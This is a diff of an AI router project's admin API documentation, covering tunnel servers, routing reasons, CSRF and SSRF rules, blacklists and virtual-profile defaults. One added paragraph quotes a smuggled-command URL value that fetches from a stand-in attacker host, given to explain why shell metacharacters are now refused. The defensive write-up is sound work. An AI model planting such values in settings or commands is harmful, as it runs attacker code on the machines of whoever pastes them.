@@ -66,7 +66,12 @@ Admin routes accept either of two credentials (see `auth/deps.py`):
 
 1. **Bearer admin token** — `Authorization: Bearer <token>`. Long-lived, intended for
    AI agents and scripts. This is what you should use headlessly.
-2. **Session cookie** — the signed `HttpOnly` cookie the browser panel uses.
+2. **Session cookie** — the signed `HttpOnly` cookie the browser panel uses. A `POST`, `PUT`, `PATCH`
+   or `DELETE` carrying that cookie is refused `403` when it arrives with a cross-site signal —
+   `Sec-Fetch-Site: cross-site`, or an `Origin` (or `Referer`, if there is no `Origin`) that is neither
+   this request's `Host` nor `BUNCHA_AI_PUBLIC_URL` (#964). A bearer request is not judged on its
+   origin, and a scripted client that sends none of those headers is allowed: the refusal is on
+   evidence, not on absence.
 
 How each credential is verified, how long it lives, how it is revoked, and what to do when one is
 lost is written up in [`authentication.md`](authentication.md).
@@ -271,6 +276,16 @@ Gotify URL). A path, a port, an IP literal and a trailing slash are all still ac
 work today; blank still means "use the address this page was browsed as", and is how the setting gets
 turned back off without a restart.
 
+Whitespace, quotes and shell metacharacters are refused at the write as well (#1008). #780's rule only
+asked whether the value *names an address*, and `http://router.example/$(curl https://evil.example/x)`
+does; #952 then found that the Claude Code card writes `export ANTHROPIC_BASE_URL=<public_url>` with
+nothing around the value, so that path is an assignment plus a command and the reader who pastes it is
+whoever owns a key, not the administrator who typed the setting. Closing the printing door left the
+writing door open — the value still stored, still exported in the config document, and still shown on
+the Settings page as though it worked. The check is the one set both earlier doors use,
+`proxy/ssrf.URL_SHELL_UNSAFE`, so the three cannot drift, and no address a deployment needs is refused:
+scheme, host, port, path, trailing slash, IP literal and the IPv6 bracket form all pass.
+
 **`log_level` names a level, and saving it changes the running process** (#781). Python has five —
 `DEBUG`, `INFO`, `WARNING`, `ERROR`, `CRITICAL`, accepted in any case and stored upper-case — and
 anything else is refused instead of being read as the default: `{"log_level": "banana"}` used to answer
@@ -469,7 +484,7 @@ The response is a `ServerCreated` — the server plus two **shown-once** secrets
   "node_type": "auto", "max_concurrent": 4, "share_scope": "owner",
   "share_windows": [], "share_windows_now": true,
   "online": false, "enabled": true, "deleted": false,
-  "model_count": 0, "routable": false,
+  "model_count": 0, "routable": false, "routable_reason": "link_down",
   "model_access_mode": "blocklist", "model_selection": [],
   "single_model_mode": false, "single_model_inferred": false, "single_model_evidence": null,
   "residency_enabled": false,
@@ -523,6 +538,27 @@ through a live tunnel and marks an engine that stopped answering behind it (#556
 already folds both modes in, so it is the single field an agent should poll: a row with
 `online: true` and `routable: false` is a machine whose link is up and whose engine is not.
 
+**While `routable` is false, read `routable_reason`** (#934). It is the first rule the request path
+would decline this machine on, one of six codes, and `null` when the row routes something:
+
+| `routable_reason` | The half that is false | Where it comes from |
+|---|---|---|
+| `owner_parked` | its owner's account is deactivated or tombstoned | #292, `owner_active: false` |
+| `disabled` | the manual switch is off | #33, `enabled: false` (read `disabled_by_guard` next: #277/#289) |
+| `degraded` | the health loop marked the engine unreachable | #556/#121, `status: "degraded"` |
+| `link_down` | no tunnel agent is connected | #245, `online: false` on a `tunnel` row |
+| `no_available_model` | nothing it advertises is routable | #99, `model_count: 0` |
+| `deleted` | the row is a tombstone | #88, `deleted: true` |
+
+One code, not the list of everything wrong: the question is what to fix first, and the rest stay
+readable as the fields above. It is the same order eligibility declines a candidate in
+(`proxy/eligibility.py::liveness_reason`), so the reason on the row and the gate that excluded the
+machine from routing are one function — which is the point. Before #934 the row carried only the
+conjunction, and a server reading `status: online`, `online: true`, `model_count: 1`,
+`routable: false`, `guard_reason: null` was reported as a lost tunnel: its switch had been off since
+2026-11-24, and its `last_seen_at` had not moved since that boot because a disabled server is never
+probed, which is the separate question #937 is holding.
+
 `GET /admin/api/v1/servers` lists everything (query `?deleted=active|deleted|all`). **The default is
 `all`** (`admin/servers.py:237`), so tombstoned servers are in the response unless you ask for `active`;
 `GET /keys` and `GET /users` use the same parameter with the same default. Count rows only after you have
@@ -537,11 +573,11 @@ replaced, `[]` clears it back to no schedule, and on a foreign server it is #141
 fields beside it — see 4.4j), `model_access_mode`, `model_selection`, `single_model_mode`, `residency_enabled` (#439, see 4.4h), `stream_to_upstream` (#434: `true`/`false` set the operator's override and the string `"default"` hands the decision back to the engine family — the third state, which a JSON `null` cannot express because `null` is this API's "leave it unchanged"; see 4.4i), `allow_nested_router` (#139, see 4.4c), `upstream_api_key` (partial; `null` leaves unchanged). `protocols` is not editable (#239, see 4.4d) — sending it is a 422, not a silent no-op. Neither is `route_matrix` (#197, see 4.4e), for the same reason. **An accepted edit that could have moved the engine's answers re-runs the full re-probe inside the request** (#328, see 4.5): `engine_url`, `upstream_api_key` set, replaced or cleared, `max_concurrent`, `single_model_mode`, the #99 mode and its model set, `allow_nested_router`, and switching the server back on. A label, a share grant, a sharing schedule (#693), and a save whose values already match the row ask the engine nothing — the comparison is against the saved row, not against which fields were sent |
 | List models with availability | `GET /servers/{id}/models` | each discovered model as `{model_id, public_id, status, available, source}` (#99, #523). `source` is `advertised` when the engine listed the id on `GET /v1/models` and `inferred` when it refused that route and a detected engine family named it elsewhere — the distinction tells you where to fix a catalog you do not like: an inferred id is corrected by giving the engine a model list, never by editing the row |
 | Measure one model here | `POST /servers/{id}/benchmark` (#413) | `{"model": "…"}` — three identical round trips of one **fixed** prompt, with the machine held and nothing waiting: `first_answer_ms` (pays any load plus a cold prefix), `resident_answer_ms` (pays neither), and `generate_ms` at a fixed output size. The response derives `discarded_prefill_ms` (`first − resident` — the prefill cache a hand-over throws away, which is #381's term and had never been measured), `prefill_ms_per_kchar` (**only for a run whose `start_state` says the model was already resident** — a press that had to load pays the load inside `first`, and a load-dominated number wearing a prefill unit is how #381's ceiling gets set wrong, #417) and `decode_tps`. `observed_load_ms` is this pair's median load from traffic at the moment of the run, returned **beside** the measured figures and never averaged with them. Refused 422 (model not advertised), 409 (anything in flight or queued), 429 (this machine's presses in 24 h — `benchmark_max_runs_per_day`), 403 (#292). Full contract in 4.4g |
-| Gate routing off/on | `POST /servers/{id}/disable` · `/enable` | operator switch (#33), independent of health. **Disable cuts** (#406, reversing #124's drain, ruled 2026-12-13): nothing new is admitted, callers parked in this machine's queue are released — awarded another server that can serve them where one exists, ended with `503 server_offline` where none is — and its conversation residency ends. The single thing preserved is the request already running: it keeps its slot and finishes without an error, and the slot it frees goes to nobody. An enable reverses the flag and re-admits nothing, since each released waiter was answered at the instant of the switch. It is also not a connection cut (#245, by design): a tunnel server's agent stays connected, keeps reporting health, and keeps refreshing its model rows, so the status reads online while disabled and re-enabling needs no agent restart and no forced re-probe of the **agent**. What marks it off is a second badge beside that status — `disabled`, `guard off` (#277), `address off` (#289) — on the Servers card and, since #348, on the Dashboard, Servers and Analytics stats tables and the dashboard's live poll too. `regenerate-token` / `revoke` / `DELETE` (and a tunnel dropping) fail **every** queued waiter with 503, including those another server could have served — gone fails all, switched off releases what can still be served. `/enable` is the **owner's** action: on a server the caller does not own it answers 403 (#194 — see the authority rule below), while `/disable` stays allowed to an admin. A real off→on enable of a **direct** server does force one re-probe (#328): a row that sat disabled got no answer while it was off, so its models and route verdicts are as stale as the switch |
+| Gate routing off/on | `POST /servers/{id}/disable` · `/enable` | operator switch (#33), independent of health. **Disable cuts** (#406, reversing #124's drain, ruled 2026-12-13): nothing new is admitted, callers parked in this machine's queue are released — awarded another server that can serve them where one exists, ended with `503 server_offline` where none is — and its conversation residency ends. The single thing preserved is the request already running: it keeps its slot and finishes without an error, and the slot it frees goes to nobody. An enable reverses the flag and re-admits nothing, since each released waiter was answered at the instant of the switch. It is also not a connection cut (#245, by design): a tunnel server's agent stays connected, keeps reporting health, and keeps refreshing its model rows, so the status reads online while disabled and re-enabling needs no agent restart and no forced re-probe of the **agent**. What marks it off is a second badge beside that status — `disabled`, `guard off` (#277), `address off` (#289) — on the Servers card and, since #348, on the Dashboard, Servers and Analytics stats tables and the dashboard's live poll too. `regenerate-token` / `revoke` / `DELETE` (and a tunnel dropping) fail **every** queued waiter with 503, including those another server could have served — gone fails all, switched off releases what can still be served. `/enable` is the **owner's** action: on a server the caller does not own it answers 403 (#194 — see the authority rule below), while `/disable` stays allowed to an admin. A real off→on enable forces one re-probe when the engine can be asked (#328, #636, #1044): always for a **direct** server, and for a tunnel server whose agent is connected; a row that sat disabled got no answer while it was off, so its models and route verdicts are as stale as the switch. With a tunnel agent away nobody can be asked and the enable succeeds without a probe |
 | Read the connect command again | `GET /servers/{id}/connect-instructions` | the same `docker_command` create returned, with the token replaced by `<PASTE_TUNNEL_TOKEN_FROM_CREATE>` (added with the MCP runbook, #62, `admin/servers.py:295-344`). **Non-destructive**: a lost or copy-pasted-out command is recoverable without rotating the live token, because the `tunnel_token` itself is shown only by create and rotate |
 | Rotate tunnel token | `POST /servers/{id}/regenerate-token` | returns a new `ServerCreated` with a fresh `tunnel_token` + `docker_command`. **Owner-only** (#243 A): on a server the caller does not own it answers `403` — minting a token re-credentials someone else's machine and drops their live agent. A peer that had already opened a socket with the old token and was waiting to send `hello` is refused at `hello`, so rotation cannot be beaten by an arrival already in flight (#948). `revoke` below stays the admin's lever for stopping a server without taking it over |
 | Take offline now | `POST /servers/{id}/revoke` | drops the live tunnel connection, and refuses a socket that had authenticated but not yet registered: the token is checked again at `hello`, so a revocation landing inside the 10 s handshake wait closes the door rather than being missed (#948) |
-| Soft-delete | `DELETE /servers/{id}` (204) | tombstone: anonymizes the server but keeps its analytics |
+| Soft-delete | `DELETE /servers/{id}` (204) | tombstone: anonymizes the server but keeps its analytics. Its `status` stays `offline` — a discovery cycle that was already in flight when the delete landed writes nothing onto the row, neither the status nor its model rows (#973) |
 | Read who changed it | `GET /servers/{id}/edits` (#243 D) | the administrator edits this server received while its owner was not in the room, newest first: `{id, actor_name, at, source, changes}` where `changes` are plain sentences (`"max concurrent 8 to 3"`, `"hid 2 model(s): …"`) and `source` is the surface the write arrived on (#285) — `rest`, `web`, `config_import` or `config_restore` (#286: a config import declared as a backup restore), `cascade` for a server tombstoned because its owner's account was deleted (#299), `engine_inference` for a row discovery's fingerprint cycle wrote (#255 — not a surface, and no human backs it), or `null` for a row written before #285 recorded one, which the router reports rather than guessing. Per-model changes appear here too, naming the model (`"changed model 'alpha' defaults: temperature 0.2 → 0.7"`), because the trail is the owner's only view of what happened on their machine while they were away. Owner-or-admin only — a grantee gets `404` — and a tombstoned server still answers, since a deleted server's history is what its owner needs afterwards. `limit` 1–200, default 50. The same rows are rendered for the owner as a page — the panel route `GET /servers/{id}/edits`, with no `/admin/api/v1` prefix (#285) |
 
 `PATCH` example (rename + open sharing to specific users + set an upstream key):
@@ -631,7 +667,9 @@ settings form, and a `POST /admin/api/v1/config` entry:
   did it, when, what (`"max concurrent 8 to 3"`, `"hid 2 model(s): …"`) and which surface wrote it
   (#285: `rest`, `web`, `config_import` — required on the write, so no row is anonymous), read back
   through `GET /servers/{id}/edits` above and printed as the newest line on the owner's server card,
-  which links to the panel's own history page for the whole trail (#285). Revocation, disable, a
+  which links to the panel's own history page for the whole trail (#285). That card line is
+  dismissable (#978) — `POST /servers/{id}/edits/dismiss`, owner only, stamps a cutoff the card reads
+  — and a dismiss changes nothing this door returns: every row is still there and still listed. Revocation, disable, a
   forced `refresh`, a name roll and delete write a row too — those are levers an owner cannot see
   any other way. The actor's username is copied into the row, so renaming or deleting that
   account later cannot rewrite history, and nothing secret is stored: no engine URL credential, no
@@ -887,6 +925,8 @@ routed surfaces that origin actually mounts:
 | `POST /v1/audio/translations` | `audio_translations` | `{"model": <a loaded model>}`, expects `file` |
 | `POST /v1/moderations` | `moderations` | `{"model": <a loaded model>}`, expects `input` |
 | `POST /v1/messages/count_tokens` | `count_tokens` | the same body on the Anthropic door, expects `messages` |
+| `POST /v1/systemone` | `systemone` | `{"model": <a loaded model>}`, expects `state` (#913) |
+| `POST /v1/decisions` | `decisions` | `{"model": <a loaded model>}`, expects `input` (#913) |
 
 The body names **one model this origin has already loaded** and nothing else (#310). LM Studio refuses
 an empty body by complaining about the model — `Missing required parameter: 'model'`, `No models
@@ -917,30 +957,37 @@ Each answers one of **three** words, and the third is the load-bearing one:
 
 **An empty map means nobody has asked** (#239's rule carried onto the new dimension), and a `unmeasured`
 verdict is never read as "not supported": a wrong `unsupported` takes a working host out of routing,
-which is the failure #64 refuses to guess at either. Two surfaces are absent from the matrix by decision,
-and read as unmeasured rather than refused: **the two decision doors** (#913 routes `/v1/systemone` and
-`/v1/decisions`, but the battery does not dial them — two more `POST`s to every engine on every cycle to
-settle a surface almost no engine mounts, so the trade was asked on #913, and an unprobed door is settled by
-one caller's request and remembered under #233 meanwhile) and **realtime** (a WebSocket upgrade needs its own
-probe shape). `chat` is not
-probed because the battery only ever runs on a cycle whose `/v1/models` answered: the OpenAI floor is
-already proven by that request.
+which is the failure #64 refuses to guess at either. Two surfaces are absent from the matrix by decision
+and read as unmeasured rather than refused: **realtime** (a WebSocket upgrade needs its own probe shape
+rather than this JSON one), and `chat`, which is not probed because the battery only ever runs on a cycle
+whose `/v1/models` answered: the OpenAI floor is already proven by that request.
+
+**The two structured-decision doors are dialled** (#913, maintainer's ruling of 2026-12-22: the traffic
+those doors have never carried is the record of how poorly they were supported, not of a surface nobody
+wants, so they get first-class treatment and two more `POST`s per engine per fingerprint cycle is what
+first-class costs). Each is keyed on the field only *its* shape demands — `state` for `/v1/systemone`,
+`input` for `/v1/decisions` — because both shapes also demand `questions`, and a claim that named the
+shared field would let one door's validation sentence vouch for the other. This is a **per-machine** fact
+about whether an origin mounts the door; whether one *model* on it answers it is the declared
+`systemone` / `decisions` capability (#64), which no engine endpoint reports and this battery cannot infer.
 
 **A surface the router already knows is never dialled (#329).** Each engine family's adapter states what
 the family mounts at every version band this project has measured
 (`proxy/engines/base.py`'s `KnownBand`), and discovery applies that band *before* the battery runs: the
 battery posts only the routes the table cannot settle, and a door whose every surface is settled gets no
-control `POST` either. Registering an oMLX 0.7.2 server therefore answers all nine surfaces with
-**zero route requests** instead of the twenty the full battery spends (one `OPTIONS` and one `POST` per
-path, plus one control `POST` per door). Four rules keep that from becoming a guess:
+control `POST` either. Registering an oMLX 0.7.2 server therefore answers the nine surfaces its band
+measured with **zero route requests**, and dials only the two decision doors, which no band carries because
+every band was measured before #913 put them in the registry: five requests, against the twenty-three the
+first cycle of a build nobody has shipped an answer for spends (one `OPTIONS` and one `POST` per path, plus
+one control `POST` per door). Four rules keep that from becoming a guess:
 
 * **a band is scoped to the version it was measured at** — `0.7.2` and nothing else, never "up to 0.7.2".
   A newer build, a suffixed build (`0.7.2rc1`), and an engine that publishes no version at all match
   nothing and keep their full battery. That is the only direction safe to get wrong: an extra probe costs
   a request, a stale refusal costs a working host its traffic;
 * **what ships is only what a battery has actually answered on a real machine**, with the host, version,
-  date and key state quoted in the verdict's evidence — today that is oMLX 0.7.2 (all nine, keyed, on
-  one oMLX host, 2026-11-03) and Strata 0.1.45 (`responses` and `count_tokens` only: its battery ran
+  date and key state quoted in the verdict's evidence — today that is oMLX 0.7.2 (all nine it was asked,
+  keyed, on one oMLX host, 2026-11-03) and Strata 0.1.45 (`responses` and `count_tokens` only: its battery ran
   without an engine key, so the seven negatives it produced are one machine's agreeing `404` pair rather
   than something this router claims about every deployment of the family). Whether those seven belong in
   the band is **#359**'s open question, and it is a decision rather than a detail precisely because a
@@ -952,11 +999,11 @@ path, plus one control `POST` per door). Four rules keep that from becoming a gu
 * **the engine's own recorded word outranks the table.** A route this origin has answered keeps its stored
   verdict, evidence and stamp through a cycle that settles it from the band; the table fills only the
   routes nobody has ever answered here. A route neither settled gets no row, so the table never invents
-  nine `unmeasured` claims;
+  eleven `unmeasured` claims;
 * **it is visibly not an observation of this machine.** A shipped verdict reports
   `route_matrix_sources: known-by-version`, its badge reads `no images (known)`, its tooltip says nothing was
   asked of this engine and what to do about it, and the settings sentence names how many of the badges are
-  shipped knowledge. *Refresh models* ignores the table and asks the engine all nine, so the operator's
+  shipped knowledge. *Refresh models* ignores the table and asks the engine all eleven, so the operator's
   recovery action is still the truth.
 
 **Routing acts on a shipped verdict (#330, maintainer's answer of 2026-11-04).** The eligibility read
@@ -1006,8 +1053,22 @@ it the serializer raised and discovery logged `discovery_route_matrix_rejected` 
 widening the vocabulary silently cost a machine its whole matrix; and *"which of my machines lack
 `/v1/responses`?"* (#327, #330) is a question only rows can answer. The evidence cap is unchanged
 (`MAX_SIGNALS_PER_ROUTE`, three names per route) because it bounds one row, and there is no document-wide
-bound left to exceed. A server with no rows has never been asked: the payload reads `{}`, not nine
-`unmeasured` claims (#239's rule that an absence is not a verdict).
+bound left to exceed. A server with no rows has never been asked: the payload reads `{}`, not a row of
+`unmeasured` claims per surface (#239's rule that an absence is not a verdict).
+
+**A row can also carry one sentence from a caller** (#913, maintainer's ruling of 2026-12-22: a door's
+logprobs complaint *"may explain a failure to an operator; it may never exclude a host from routing, and no
+capability is inferred from error text"*). When a structured-decision door answers a request with a refusal
+whose body complains about logprobs — the thing a decision answer's calibrated probabilities come from — the
+router relays that body verbatim as §7 requires **and** records one sentence on that machine's card. It is
+not a verdict and not an evidence name: the row keeps whatever the battery settled, and a route nobody has
+answered gets a row saying `unmeasured` with `source = native-read`, the one source outside
+`ROUTING_TRUSTED_SOURCES` (#317's tier rule, kept by #330). Nothing else reads it — eligibility, dispatch's
+skip, and the candidate walk all act on verdicts and sources, so a door that refused one caller over its
+logprobs mode is still a candidate for the next one, and the next fingerprint cycle keeps the sentence
+rather than deleting it with the answers it replaces. The card prints it as one line under the route-matrix
+paragraph; it is not in the REST payload, because it is an explanation of a failure rather than a fact
+routing depends on, and a client that needs the engine's own words already received them.
 
 It is read-only for the reason #239 removed the protocol pin: a hand-set verdict could only ever be
 overwritten by the next probe, so the recovery action for a mis-probe is a re-probe. Naming `route_matrix`
@@ -1207,6 +1268,13 @@ owner runs their engine, so #206's read rule applies), the **`MEASURED` block of
 whole window, and this call's own response. The web surface is
 `POST /servers/{server_id}/benchmark` with `model` and `csrf_token` as form fields, and its button sits
 in that same column.
+
+**An administrator may benchmark a foreign server, recorded and announced (#1038).** The existing
+refusals stay (422, 409, 429, 403 for a deactivated owner). Every accepted foreign press writes a durable
+`serveredit` row naming the actor and the model, and the owner gets a `server_edited_by_admin`
+notification batched to at most one per server per rolling 24 hours so a calibration sweep is not a
+storm; owner presses write no edit row. The owner's server card shows the requester's username beside
+the latest Measured figure (`requested_by` on the benchmark row, named in `_benchmark_cells`).
 
 ### 4.4h Conversation residency enforcement (`residency_enabled`, #439, bounded by #441)
 
@@ -1488,13 +1556,14 @@ machine" as "nobody can be asked", and cost an operator who loaded a model on a 
 saved, the profile dropdown listed the new model, and routing stayed on the cached list until they
 pressed the button. With the agent away there is genuinely nobody to ask, so nothing is dialled and
 nothing is lost: the row saves, the settings page says the engine was not re-tested, and the agent's
-next discovery cycle (§4.5) reads whatever changed. The enable switch keeps asking nothing of a tunnel
-row — its agent's cycles keep running while the row is disabled (#245), so the switch has nothing
-left to learn — and `POST /servers/{id}/refresh` remains the unconditional act on both modes.
+next discovery cycle (§4.5) reads whatever changed. An enable obeys the same reachability rule
+(#1044): a tunnel row whose agent is connected is force-re-probed, while one whose agent is away is
+enabled without a probe, because there is nobody to ask. `POST /servers/{id}/refresh` remains the
+unconditional act on both modes.
 
 The cost is stated rather than hidden: a save that triggers the probe costs the engine the
 fingerprint requests, the model list, the per-model enrichment, one native load-state GET on the
-families that publish it, and the nine route probes (#197). On a single-model-mode card those probes
+families that publish it, and the eleven route probes (#197). On a single-model-mode card those probes
 can move what is resident. Nothing new is being asked of the engine — this is the battery the button
 already runs — it now runs without the operator pressing it. What it still does not do is write a
 setting: `protocols` and `route_matrix` have no writer but discovery (#239, #197), and a re-probe
@@ -1520,7 +1589,7 @@ What it rewrites, in full — the button used to promise less than it did (#239)
   mis-probe;
 - the server's **route matrix** (#197, see 4.4e): the same battery, aimed at the router's other routed
   surfaces, replaces every route it asked — so a route the origin has since dropped cannot keep a
-  stale `supported`, and a route it has gained is claimed on this cycle. A refresh asks all nine: it
+  stale `supported`, and a route it has gained is claimed on this cycle. A refresh asks all eleven: it
   **ignores the shipped support matrix** (#329), which is what makes the button the operator's recovery
   from a wrong shipped claim, and its rows stop being `known-by-version` as it writes them;
 - each model row's per-door `embedding` observation, re-derived from the origin's answers. A door
@@ -1568,7 +1637,8 @@ excludes a direct one** (#556). Until that fix, a tunnel row's liveness was read
 connection alone, so a machine the badge already called unreachable kept taking traffic: one host
 on this fleet was dispatched 204 requests in 24 h and failed all 204 of them, with no refusal row
 naming it. `online` and `routable` now disagree in exactly that situation — the link is up, the
-engine behind it is not.
+engine behind it is not — and `routable_reason` names it as `degraded` rather than leaving the reader
+to tell that apart from a dead link (#934).
 
 **What the window looks like from the outside.** Until the badge flips, a dead direct server is
 still eligible and requests sent to it fail as ordinary upstream/transport errors — visible
@@ -1621,7 +1691,9 @@ only, #243), `DELETE /admin/api/v1/models/{row_id}/cost` (#229: the API's only w
 `GET /admin/api/v1/model-params/fields` (the structured-field contract an API or MCP consumer builds the
 same form from), `PATCH /admin/api/v1/model-params/{row_id}`,
 `POST /admin/api/v1/model-params/{row_id}/copy`,
-`POST /admin/api/v1/model-params/{row_id}/apply-to-server`
+`POST /admin/api/v1/model-params/{row_id}/apply-to-server`;
+**virtual-model generation defaults** (#992) live on `params` of `/admin/api/v1/virtual` and merge
+request > profile > model row, field by field
 
 **Model capability tags** (#64) — `GET /admin/api/v1/model-capabilities`,
 `GET /admin/api/v1/model-capabilities/fields` (the vocabulary, so a consumer can declare the same keys the
@@ -1827,15 +1899,24 @@ answers `restore_skipped` — see §6a)
 ### Routing blacklist (`/blacklist`) — one's own opt-out (#691)
 - `GET /blacklist` — the caller's own exclusions, oldest first: `[{id, kind(server|owner), server_id,
   server_name, owner_id, owner_name}]`. Only these; the list is private state, and there is no route
-  that reads another account's.
+  that reads another account's. `server_name` is **`null` when the viewer cannot see that server**
+  (#962): an entry is created by `server_id`, so a name resolved unconditionally would let an account
+  walk the ids and read back machines it neither owns nor holds a grant for. The predicate is
+  `analytics.server_is_visible()` — own it, `share_scope: all`, or a specific grant — the same rule the
+  Servers and Analytics reads apply (#206), so the id is still returned (the entry has to be removable)
+  and the withheld name is `null`, never a value or a guess. `owner_name` is not withheld: #645
+  publishes usernames to every signed-in account.
 - `POST /blacklist` `{server_id}` **or** `{owner_id}` — exactly one, `422` otherwise. Adds one
   exclusion and answers `201` with the resolved entry. `owner_id` excludes that account's whole
   fleet, **present and future servers alike**: the row names the owner, not a list of machines, so a
   server minted after the blacklist is covered without anyone extending it (the ruling, comment
-  23293). The target must exist and not be tombstoned (`404`); a duplicate answers `409`; an
-  account cannot blacklist **itself** as an owner (`422` — the exclusion exists to keep *another*
-  account's fleet out). Blacklisting one of your own servers is allowed: the ruling says "independent
-  of who owns them".
+  23293). A `server_id` target must exist, not be tombstoned, and be visible to the caller
+  (`analytics.server_is_visible()` — own, `share_scope: all`, or a grant); a missing or invisible
+  server both answer `404` (#1017, amending #691's target rule), so the endpoint cannot enumerate the
+  fleet. An `owner_id` target must be a live account (`404`) — every username is already public on the
+  Leaderboard (#645), so the owner half is unchanged. A duplicate answers `409`; an account cannot
+  blacklist **itself** as an owner (`422` — the exclusion exists to keep *another* account's fleet
+  out). Blacklisting one of your own servers is allowed.
 - `DELETE /blacklist/{entry_id}` — removes one of the caller's own exclusions (`204`). An entry that
   is not this account's answers `404`, as does an unknown id.
 - **Evaluation** is `proxy/eligibility.py::authorized_servers`, inside the share-scope envelope and
@@ -1845,7 +1926,8 @@ answers `restore_skipped` — see §6a)
   sharing grant: it never widens who may serve whom — #141, #570 and #208 are untouched — and it
   binds the account's own requests only, so an anonymous caller (which has no account and no list)
   is unaffected. Page equivalent: the **Routing blacklist** card on the Profile page, which adds and
-  removes by name (resolved case-insensitively among live rows, #677's fold).
+  removes by name (resolved case-insensitively among live rows, #677's fold); a server the caller
+  cannot see gets the same "No server you can see is named …" refusal as a missing one (#1017).
 
 ### Notification channels (`/channels`) — one's own alert destinations (#683)
 
@@ -1872,9 +1954,13 @@ administrator may neither widen nor narrow another account's channels.
   `target` is validated on the way in: `http`/`https`, a host, no query string, no userinfo, at most
   2048 characters (the rules `notify_gotify_url` already had, #274's leak shape), **and** it must
   resolve, and must not resolve into the always-blocked tier — link-local, the cloud metadata
-  endpoints, reserved bands. Private and loopback addresses are accepted on purpose: the common Gotify
-  is a LAN container, and a multi-tenant deployment already lets an account dial private addresses
-  through its own direct-mode servers under the shipped `allow_private_engine_urls=True`. A duplicate
+  endpoints, reserved bands. Private and loopback addresses follow `allow_private_engine_urls`
+  (#1011): permitted with the default on (the common LAN Gotify), refused when it is off. The
+  delivery path resolves again before connecting and refuses a moved/blocked/private answer, logging
+  `notify_channel_refused` rather than silently delivering or dropping, and the rule is then enforced
+  on the socket that opens: a peer in the blocked tier, or a private one with the switch off, is closed
+  before the alert is written and reported as a failed delivery, logging `notify_delivery_peer_refused`
+  (#1011's amendment — two lookups can get two answers). A duplicate
   of the same provider and target answers `409`, as does adding past
   `MAX_CHANNELS_PER_USER` (10) — the bus's per-minute guard counts *events*, not rows, so an
   unbounded number of channels per account would be one account spending everybody's budget.
@@ -1913,17 +1999,21 @@ other recipients. Page equivalent: the **Notification channels** card on the Pro
 and remove, over the same code paths.
 
 ### Virtual profiles (`/virtual`)
-- `POST /virtual` `{name, strategy(any|best|fastest|custom), entries:[model ids], share_scope, share_user_ids}`.
+- `POST /virtual` `{name, strategy(any|best|fastest|custom), entries:[model ids], params?, share_scope, share_user_ids}`.
 - `GET /virtual`, `PATCH /virtual/{id}`, `DELETE /virtual/{id}`. `entries` are ordered concrete
-  model ids (bare or `server/model`).
-- **A profile carries no generation defaults (#701).** A pool chooses which models may answer the name, not
-  how they generate: a request through a profile is filled from the defaults stored on the row of the model
-  that answers it, each field injected only where the request left it **unset**, exactly as it would be on a
-  direct request to that model. So one profile name can legitimately be served with different sampling values,
-  because its entries are different models with different rows. Nothing here stores a default against a
-  profile name and nothing falls back to one — per-profile overrides were ruled a feature to design on their
-  own, not a gap to paper over. Where the values live and who may write them: *Model generation params*
-  (`/model-params`) below.
+  model ids (bare or `server/model`). `params` is the profile's generation-defaults object (#992),
+  validated by the same rules as `/model-params`; `PATCH` with `"params": null` or `{}` clears it,
+  and omitting `params` leaves it alone. The response includes `params`.
+- **A profile can carry generation defaults, merged field by field (#992).** A request through a virtual
+  model resolves each generation parameter in the order **request > profile > answering model row**: a
+  value the request itself sent wins; a parameter the request left unset takes the profile's `params`
+  value; one neither specified takes the stored default on the row of the model that actually answers it.
+  This replaces the earlier #701 rule under which a profile carried no defaults and the answering model's
+  row always supplied them; the maintainer reversed that ruling in #992 (2026-12-22) and ruled the
+  precedence in the #992 decision comment (2026-12-23). Profile defaults apply on the same
+  OpenAI-shaped generation doors as model defaults (chat completions, completions, responses, compact) —
+  not Anthropic `/v1/messages`, embeddings, images, audio, moderation or realtime. Where the values live
+  and who may write them: *Model generation params* (`/model-params`) below.
 - **Tombstone semantics (#168 gap 2):** `DELETE` tombstones the profile (`204`, idempotent on
   re-delete) instead of removing the row; tombstoned profiles are hidden from `GET` (404) and
   immutable (`410` on `PATCH`), resolve for nobody in routing, and release their `(owner, name)`
@@ -2028,12 +2118,15 @@ and remove, over the same code paths.
   and an apply that copies an already-identical blob records nothing, so a round-trip echo cannot fill
   an owner's history. The owner's own saves record nothing. Prices, by contrast, are owner-only to
   write (#243's strict answer) — see *Model prices*.
-- **A virtual model resolves to a row before these defaults are read (#701).** A profile is a pointer with
-  no defaults of its own, so a request that names one is filled from the stored defaults of the model that
-  answers it — the same values that apply when that model is called directly, with the caller's own fields
-  still winning. This is a rule about *where defaults live*, not a new precedence: no surface stores a
-  generation default against a profile name, which is what keeps the ruled-but-deferred idea of per-profile
-  overrides an additive change instead of a re-decision about who owns a model's defaults.
+- **A virtual model can carry generation defaults of its own (#992).** A request naming a profile
+  merges generation parameters **field by field** in the order
+  **request > profile > answering model row**: a request value wins, an unset field takes the
+  profile's `params`, and a field neither names takes the row's stored default of the model that
+  answers it. This reverses #701's earlier "nothing
+  falls back to a profile name" wording; profile defaults apply only on the OpenAI-shaped generation
+  doors (chat completions, completions, responses, compact), never Anthropic `/v1/messages`, embeddings,
+  images, audio, moderation or realtime. `params` on `POST`/`PATCH /virtual` takes the same object and
+  validation as `/model-params`, and is round-tripped in the config document.
 - Discovery never rewrites the column, so defaults survive re-discovery (the cost-column precedent).
   The browser surface is the **Params** page, reached from the sidebar or each server card's
   "Model params" link: each model expands into a labelled knob array (blank = grey *Default* =
@@ -2239,7 +2332,7 @@ hides and routing refuses: an id copied off it 404'd. It now answers them separa
 - `GET /users` (add `?deleted=active|deleted|all`; the default `all` includes tombstones),
   `POST /users` `{username, password, email, is_admin}`, `GET/PATCH /users/{id}`,
   `GET /users/{id}/edits` (#288).
-- Pending signups: `GET /users/pending`, `POST /users/pending/{id}/approve`, `DELETE /users/pending/{id}`.
+- Pending signups: `GET /users/pending`, `POST /users/pending/{id}/approve`, `DELETE /users/pending/{id}`; the Users page also offers **Deny old pending requests** (`POST /users/pending/deny-older` with `days`, #1041), deleting only `PendingSignup` rows older than that and leaving every live account untouched.
 - **Account disable / delete semantics — answer of record (#142, re-shaped by #292).**
   *Disable* suspends an account from **producing** work; it writes nothing to the account's servers.
   Client keys stop authenticating on the acting worker immediately (both disable paths evict that
@@ -2455,9 +2548,9 @@ hides and routing refuses: an id copied off it 404'd. It now answers them separa
   page posts the same document to `POST /settings` and behaves the same way: one refused field flashes
   and saves no field. With JavaScript it posts only the fields the operator changed (#372), and its
   flash names the keys that moved — `Saved: updated server_name`, or `No changes.` when the Save bar
